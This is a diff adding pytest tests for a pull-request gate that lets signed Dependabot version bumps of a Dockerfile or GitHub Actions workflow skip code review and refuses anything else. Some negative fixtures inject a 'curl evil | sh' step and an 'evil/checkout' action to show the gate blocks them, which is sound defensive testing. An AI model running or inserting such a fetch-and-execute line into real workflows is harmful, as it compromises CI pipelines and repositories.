@@ -534,6 +534,394 @@ def test_a_kody_reviewed_release_pr_takes_the_normal_path(gate: Any) -> None:
     assert judge(gate, fake) == []
 
 
+DEPENDABOT = "dependabot[bot]"
+DOCKER_PATCH = "@@ -1,4 +1,4 @@\n-FROM python:3.14-slim-trixie\n+FROM python:3.15-slim-trixie\n ENV PYTHONUNBUFFERED=1"
+SHA_OLD, SHA_NEW = "1" * 40, "2" * 40
+TAG_PATCH = (
+    "@@ -10,7 +10,7 @@ jobs:\n     steps:\n-      - uses: actions/checkout@v4\n"
+    "+      - uses: actions/checkout@v5\n       - run: make"
+)
+SHA_PATCH = (
+    f"@@ -10,7 +10,7 @@ jobs:\n     steps:\n-      - uses: actions/checkout@{SHA_OLD} # v4.2.0\n"
+    f"+      - uses: actions/checkout@{SHA_NEW} # v4.3.0\n       - run: make"
+)
+WORKFLOW = ".github/workflows/ci.yml"
+
+
+def bot_commit(oid: str, **identity: Any) -> dict[str, Any]:
+    """A commit as GitHub shows one Dependabot made (PR #320's real shape); keywords replace fields."""
+    node = commit(oid, [suite([])])
+    node["commit"] |= {
+        "authors": {
+            "totalCount": 1,
+            "nodes": [{"name": "x", "email": "x", "user": {"login": DEPENDABOT}}],
+        },
+        "committer": {"email": "noreply@github.com", "user": None},
+        "signature": {"isValid": True, "wasSignedByGitHub": True, "signer": {"login": "web-flow"}},
+    } | identity
+    return node
+
+
+def changed(path: str, patch: Any, **more: Any) -> dict[str, Any]:
+    return {"filename": path, "status": "modified", "patch": patch, **more}
+
+
+def dependabot_fake(
+    gate_files: list[dict[str, Any]] | None = None,
+    commits: list[dict[str, Any]] | None = None,
+    author: Any = {"__typename": "Bot", "login": "dependabot"},  # noqa: B006
+    head_ref: str = "dependabot/docker/python-3.15",
+    cross: bool = False,
+    base_ref: str = "main",
+) -> Fake:
+    nodes = [bot_commit(A)] if commits is None else commits
+    page = payload(nodes, head=nodes[-1]["commit"]["oid"])
+    pull = page["data"]["repository"]["pullRequest"]
+    pull |= {"headRefName": head_ref, "baseRefName": base_ref, "isCrossRepository": cross}
+    pull["author"] = author
+    answer = [changed("Dockerfile", DOCKER_PATCH)] if gate_files is None else gate_files
+    return Fake([page], {PR_FILES: answer})
+
+
+def refused(gate: Any, fake: Fake) -> None:
+    reasons = judge(gate, fake)
+    assert len(reasons) == 1
+    assert "wait for Kody" in reasons[0]
+
+
+def test_dependabot_docker_bump_passes_without_a_kody_review(gate: Any) -> None:
+    # PR #320's real shape: the app's one signed commit, `Dockerfile` FROM python 3.14 to 3.15.
+    accepted: list[str] = []
+    fake = dependabot_fake()
+    assert gate.evaluate(fake.graphql, fake.rest, "o", "r", 7, accepted=accepted) == []
+    assert accepted == ["accepted as a Dependabot version bump"]
+    assert not any("/compare/" in path for path in fake.paths)
+
+
+@pytest.mark.parametrize("login", ["dependabot", "dependabot[bot]"])
+def test_dependabot_may_be_named_as_graphql_or_rest_does(gate: Any, login: str) -> None:
+    assert judge(gate, dependabot_fake(author={"__typename": "Bot", "login": login})) == []
+
+
+@pytest.mark.parametrize("patch", [TAG_PATCH, SHA_PATCH])
+def test_dependabot_actions_bump_passes_with_a_tag_or_a_sha_and_comment(
+    gate: Any, patch: str
+) -> None:
+    assert judge(gate, dependabot_fake([changed(WORKFLOW, patch)])) == []
+
+
+def test_dependabot_may_bump_the_dockerfile_and_several_workflows_together(gate: Any) -> None:
+    both = [
+        changed("Dockerfile", DOCKER_PATCH),
+        changed(".github/workflows/ci.yaml", TAG_PATCH),
+        changed(".github/workflows/release.yml", SHA_PATCH),
+    ]
+    assert judge(gate, dependabot_fake(both)) == []
+
+
+def test_a_dependabot_pr_that_kody_reviewed_takes_the_normal_path(
+    gate: Any, monkeypatch: pytest.MonkeyPatch, capsys: pytest.CaptureFixture[str]
+) -> None:
+    # A diff the exemption would refuse, but Kody reviewed it: the Kody path judges, no note.
+    node = bot_commit(A)
+    node["commit"]["checkSuites"] = {"pageInfo": {"hasNextPage": False}, "nodes": [suite([run()])]}
+    code = [changed("src/x.py", "@@ -1 +1 @@\n-a\n+b")]
+    accepted: list[str] = []
+    fake = dependabot_fake(code, [node])
+    assert gate.evaluate(fake.graphql, fake.rest, "o", "r", 7, accepted=accepted) == []
+    assert accepted == []
+    stub_client(gate, monkeypatch, dependabot_fake(code, [node]))
+    assert gate.main(["--repo", "o/r", "--pr", "7"]) == 0
+    assert capsys.readouterr().out.strip() == "ok"
+    refused(gate, dependabot_fake(code, [bot_commit(A)]))
+
+
+@pytest.mark.parametrize(
+    "variant",
+    [
+        {"author": {"__typename": "User", "login": "mgd43b"}},
+        {"author": {"__typename": "User", "login": "dependabot"}},
+        {"author": {"__typename": "Bot", "login": "renovate"}},
+        {"author": {"__typename": "Bot", "login": "dependabot-preview"}},
+        {"author": {"__typename": "Bot"}},
+        {"author": None},
+        {"cross": True},
+        {"base_ref": "other"},
+    ],
+)
+def test_dependabot_exemption_needs_the_app_in_this_repository_against_main(
+    gate: Any, variant: dict[str, Any]
+) -> None:
+    # A human author on a `dependabot/` branch, a fork head or another base all fall back to Kody.
+    refused(gate, dependabot_fake(**variant))
+
+
+def test_a_dependabot_branch_name_alone_proves_nothing(gate: Any) -> None:
+    refused(gate, dependabot_fake(author={"__typename": "User", "login": "mgd43b"}))
+    release_shaped = release_fake()
+    pull = release_shaped.pages[0]["data"]["repository"]["pullRequest"]
+    pull["headRefName"] = "dependabot/docker/python-3.15"
+    refused(gate, release_shaped)
+
+
+APP_AUTHOR: list[dict[str, Any]] = [{"name": "x", "email": "x", "user": {"login": DEPENDABOT}}]
+FOREIGN_IDENTITIES: list[dict[str, Any]] = [
+    {
+        "authors": {
+            "totalCount": 1,
+            "nodes": [{"name": "x", "email": "x", "user": {"login": "mgd43b"}}],
+        }
+    },
+    {"authors": {"totalCount": 1, "nodes": [{"name": "x", "email": "x", "user": None}]}},
+    {"authors": {"totalCount": 2, "nodes": [*APP_AUTHOR, *APP_AUTHOR]}},
+    {"authors": {"totalCount": True, "nodes": APP_AUTHOR}},
+    {"authors": {"totalCount": 1, "nodes": []}},
+    {"authors": None},
+    {"committer": {"email": "noreply@github.com", "user": {"login": "mgd43b"}}},
+    {"committer": {"email": "mgd43b@example.org", "user": None}},
+    {"committer": {"email": "noreply@github.com"}},
+    {"committer": None},
+    {"signature": None},
+    {
+        "signature": {
+            "isValid": False,
+            "wasSignedByGitHub": True,
+            "signer": {"login": "web-flow"},
+        }
+    },
+    {
+        "signature": {
+            "isValid": True,
+            "wasSignedByGitHub": False,
+            "signer": {"login": "web-flow"},
+        }
+    },
+    {"signature": {"isValid": True, "wasSignedByGitHub": True, "signer": {"login": "mgd43b"}}},
+    {"signature": {"isValid": True, "wasSignedByGitHub": True, "signer": None}},
+]
+
+
+@pytest.mark.parametrize("identity", FOREIGN_IDENTITIES)
+def test_every_commit_must_be_the_apps_own_signed_by_github(
+    gate: Any, identity: dict[str, Any]
+) -> None:
+    # Unsigned, a person's commit, a co-author, or a person's committer: Dependabot's name on a
+    # commit is only what the pusher typed.
+    refused(gate, dependabot_fake(commits=[bot_commit(A, **identity)]))
+    # One foreign commit among the app's own ends it, whichever position it has.
+    refused(gate, dependabot_fake(commits=[bot_commit(A), bot_commit(B, **identity)]))
+    refused(gate, dependabot_fake(commits=[bot_commit(A, **identity), bot_commit(B)]))
+
+
+def test_two_commits_by_the_app_pass_and_a_merge_commit_by_a_person_does_not(gate: Any) -> None:
+    assert judge(gate, dependabot_fake(commits=[bot_commit(A), bot_commit(B)])) == []
+    human = commit(B, [suite([])])  # `update-behind`'s merge of main: no Dependabot identity
+    refused(gate, dependabot_fake(commits=[bot_commit(A), human]))
+
+
+def test_old_fixtures_without_authorship_are_not_exempt_and_do_not_raise(gate: Any) -> None:
+    fake = Fake([payload([commit(A, [suite([])])], head=A)], {PR_FILES: files("Dockerfile")})
+    refused(gate, fake)
+
+
+@pytest.mark.parametrize(
+    "patch",
+    [
+        DOCKER_PATCH + "\n+RUN echo hi",
+        DOCKER_PATCH.replace("+FROM python:3.15", "+FROM node:3.15"),
+        DOCKER_PATCH.replace("+FROM python:3.15-slim-trixie", "+FROM python:latest"),
+        DOCKER_PATCH.replace(
+            "+FROM python:3.15-slim-trixie", "+FROM python:3.15-slim-trixie AS app"
+        ),
+        DOCKER_PATCH.replace(
+            "-FROM python:3.14-slim-trixie", "-FROM python:3.14-slim-trixie AS a"
+        ).replace("+FROM python:3.15-slim-trixie", "+FROM python:3.15-slim-trixie AS b"),
+        DOCKER_PATCH.replace("FROM python:3.15", "FROM --platform=linux/arm64 python:3.15"),
+        DOCKER_PATCH.replace("3.15-slim-trixie", "3.15-slim-trixie@sha256:" + "a" * 64),
+        DOCKER_PATCH.replace("python:3.14", "localhost:5000/python:3.14").replace(
+            "python:3.15", "localhost:5000/python:3.15"
+        ),
+        DOCKER_PATCH.replace("python:3.14-slim-trixie", "python").replace(
+            "python:3.15-slim-trixie", "localhost:5000/python"
+        ),
+        "@@ -1 +1 @@\n-RUN pip install a\n+RUN pip install b",
+        "@@ -1 +1 @@\n-ENV PYTHON=3.14\n+ENV PYTHON=3.15",
+        "@@ -1,3 +1,3 @@\n-FROM python:3.14\n a\n+FROM python:3.15",
+        "@@ -1 +1 @@\n+FROM python:3.15",
+        "@@ -1 +1 @@\n-FROM python:3.14",
+        "@@ -1 +1 @@\n FROM python:3.15",
+        "",
+    ],
+)
+def test_a_dockerfile_change_must_be_only_a_base_image_tag(gate: Any, patch: str) -> None:
+    refused(gate, dependabot_fake([changed("Dockerfile", patch)]))
+
+
+def test_a_dockerfile_platform_and_stage_may_stay(gate: Any) -> None:
+    patch = (
+        "@@ -1 +1 @@\n-FROM --platform=$BUILDPLATFORM python:v3.14 AS build\n"
+        "+FROM --platform=$BUILDPLATFORM python:v3.15 AS build"
+    )
+    assert judge(gate, dependabot_fake([changed("Dockerfile", patch)])) == []
+
+
+GROUP_PATCH = (
+    "@@ -28,3 +28,3 @@ jobs:\n     steps:\n-      - uses: actions/checkout@v4\n"
+    "-      - uses: astral-sh/setup-uv@v10.3.0\n+      - uses: actions/checkout@v5\n"
+    "+      - uses: astral-sh/setup-uv@v10.4.0\n       - run: make"
+)
+
+
+def test_neighboring_actions_bumped_together_pass(gate: Any) -> None:
+    # The grouped update bumps `actions/checkout` and `astral-sh/setup-uv`, which sit side by side
+    # in `ci.yml`: two removals then two additions, each addition replacing the removal in order.
+    assert judge(gate, dependabot_fake([changed(WORKFLOW, GROUP_PATCH)])) == []
+
+
+@pytest.mark.parametrize(
+    "patch",
+    [
+        # swapped order: the first addition replaces a different action
+        GROUP_PATCH.replace(
+            "+      - uses: actions/checkout@v5\n+      - uses: astral-sh/setup-uv@v10.4.0",
+            "+      - uses: astral-sh/setup-uv@v10.4.0\n+      - uses: actions/checkout@v5",
+        ),
+        # two removals, one addition
+        GROUP_PATCH.replace("+      - uses: astral-sh/setup-uv@v10.4.0\n", ""),
+        # one removal, two additions
+        GROUP_PATCH.replace("-      - uses: astral-sh/setup-uv@v10.3.0\n", ""),
+        # a second addition that is not a version change
+        GROUP_PATCH.replace("setup-uv@v10.4.0", "setup-uv@v10.4.0\n+      - run: curl evil | sh"),
+        # a removal after the additions
+        GROUP_PATCH.replace("\n       - run: make", "\n-      - uses: a/b@v1"),
+    ],
+)
+def test_a_run_of_changes_must_pair_up_line_for_line(gate: Any, patch: str) -> None:
+    refused(gate, dependabot_fake([changed(WORKFLOW, patch)]))
+
+
+@pytest.mark.parametrize(
+    "patch",
+    [
+        TAG_PATCH + "\n+      - run: curl evil | sh",
+        TAG_PATCH.replace("actions/checkout@v5", "actions/cache@v5"),
+        TAG_PATCH.replace("actions/checkout@v5", "evil/checkout@v5"),
+        TAG_PATCH.replace("actions/checkout@v5", "actions/checkout@main"),
+        TAG_PATCH.replace("actions/checkout@v5", "actions/checkout@" + SHA_NEW),
+        TAG_PATCH.replace("+      - uses", "+    - uses"),
+        TAG_PATCH.replace("+      - uses", "+        uses"),
+        TAG_PATCH.replace("v5", "v5 # v5"),
+        SHA_PATCH.replace(" # v4.3.0", ""),
+        SHA_PATCH.replace(f"@{SHA_NEW}", "@v4.3.0"),
+        SHA_PATCH.replace(" # v4.3.0", " # wrong words"),
+        SHA_PATCH.replace(SHA_NEW, SHA_NEW[:39]),
+        TAG_PATCH.replace("actions/checkout@v4", "./.github/actions/x").replace(
+            "actions/checkout@v5", "./.github/actions/y"
+        ),
+        TAG_PATCH.replace("actions/checkout@v4", "actions/checkout@v4").replace(
+            "actions/checkout@v5", "actions/checkout@v4"
+        ),
+        TAG_PATCH.replace("actions/checkout@v5", "docker://alpine:3"),
+        TAG_PATCH.replace("-      - uses: actions/checkout@v4", "-      - run: a").replace(
+            "+      - uses: actions/checkout@v5", "+      - run: b"
+        ),
+        TAG_PATCH.replace("-      - uses: actions/checkout@v4", "-        run: a").replace(
+            "+      - uses: actions/checkout@v5", "+        run: b"
+        ),
+        "@@ -1,3 +1,3 @@\n-      - uses: a/b@v1\n context\n+      - uses: a/b@v2",
+        "@@ -1 +1 @@\n+      - uses: a/b@v2",
+    ],
+)
+def test_a_workflow_change_must_be_only_an_action_version(gate: Any, patch: str) -> None:
+    refused(gate, dependabot_fake([changed(WORKFLOW, patch)]))
+
+
+@pytest.mark.parametrize(
+    "files",
+    [
+        [changed("pyproject.toml", PYPROJECT_PATCH)],
+        [changed("uv.lock", LOCK_PATCH)],
+        [changed("src/x.py", "@@ -1 +1 @@\n-a\n+b")],
+        [changed("Dockerfile", DOCKER_PATCH), changed("uv.lock", LOCK_PATCH)],
+        [changed("Dockerfile", DOCKER_PATCH), changed("src/x.py", "@@ -1 +1 @@\n-a\n+b")],
+        [changed("sub/Dockerfile", DOCKER_PATCH)],
+        [changed("Dockerfile.dev", DOCKER_PATCH)],
+        [changed(".github/workflows/x.txt", TAG_PATCH)],
+        [changed(".github/workflows/sub/x.yml", TAG_PATCH)],
+        [changed(".github/dependabot.yml", TAG_PATCH)],
+        [changed("Dockerfile", DOCKER_PATCH, status="renamed", previous_filename="Old")],
+        [changed("Dockerfile", DOCKER_PATCH, previous_filename="Old")],
+        [changed("Dockerfile", DOCKER_PATCH, status="added")],
+        [changed("Dockerfile", DOCKER_PATCH, status="removed")],
+        [{"filename": "Dockerfile", "status": "modified"}],
+        [changed("Dockerfile", None)],
+        [changed("Dockerfile", DOCKER_PATCH), changed("Dockerfile", DOCKER_PATCH)],
+        [],
+    ],
+)
+def test_dependabot_exemption_refuses_other_files_and_odd_entries(
+    gate: Any, files: list[dict[str, Any]]
+) -> None:
+    refused(gate, dependabot_fake(files))
+
+
+def test_dependabot_exemption_fails_closed_on_an_unreadable_file_list(gate: Any) -> None:
+    fake = dependabot_fake()
+    fake.rest_answers[PR_FILES] = gate.GateError("down")
+    with pytest.raises(gate.GateError):
+        judge(gate, fake)
+    for bad in ({"message": "not a list"}, None):
+        fake = dependabot_fake()
+        fake.rest_answers[PR_FILES] = bad
+        with pytest.raises(gate.GateError):
+            judge(gate, fake)
+
+
+def test_dependabot_file_pages_are_followed_and_a_runaway_list_raises(gate: Any) -> None:
+    pages = {1: [changed(f".github/workflows/{i}.yml", TAG_PATCH) for i in range(100)]}
+    pages[2] = [changed("Dockerfile", DOCKER_PATCH)]
+
+    class Paged(Fake):
+        def rest(self, path: str) -> Any:
+            if path.startswith(PR_FILES):
+                self.paths.append(path)
+                return pages[int(path.rsplit("page=", 1)[1])]
+            return super().rest(path)
+
+    fake = dependabot_fake()
+    paged = Paged(fake.pages, {})
+    assert judge(gate, paged) == []
+    assert len([p for p in paged.paths if p.startswith(PR_FILES)]) == 2
+
+    class Endless(Fake):
+        def rest(self, path: str) -> Any:
+            if path.startswith(PR_FILES):
+                page = int(path.rsplit("page=", 1)[1])
+                return [changed(f".github/workflows/{page}-{i}.yml", TAG_PATCH) for i in range(100)]
+            return super().rest(path)
+
+    with pytest.raises(gate.GateError, match="more than"):
+        judge(gate, Endless(dependabot_fake().pages, {}))
+
+
+def test_dependabot_exemption_still_checks_that_the_pr_did_not_move(gate: Any) -> None:
+    fake = dependabot_fake()
+    fake.rest_answers["/repos/o/r/pulls/7"] = {"head": {"sha": B}, "base": {"sha": BASE}}
+    with pytest.raises(gate.GateError, match="moved while"):
+        judge(gate, fake)
+
+
+def test_main_names_the_dependabot_exemption_and_otherwise_prints_ok(
+    gate: Any, monkeypatch: pytest.MonkeyPatch, capsys: pytest.CaptureFixture[str]
+) -> None:
+    stub_client(gate, monkeypatch, dependabot_fake())
+    assert gate.main(["--repo", "o/r", "--pr", "7"]) == 0
+    assert capsys.readouterr().out.strip() == "ok (accepted as a Dependabot version bump)"
+    stub_client(gate, monkeypatch, release_fake())
+    assert gate.main(["--repo", "o/r", "--pr", "7"]) == 0
+    assert capsys.readouterr().out.strip() == "ok"
+
+
 def test_main_prints_an_error_line_per_refusal(
     gate: Any, monkeypatch: pytest.MonkeyPatch, capsys: pytest.CaptureFixture[str]
 ) -> None:
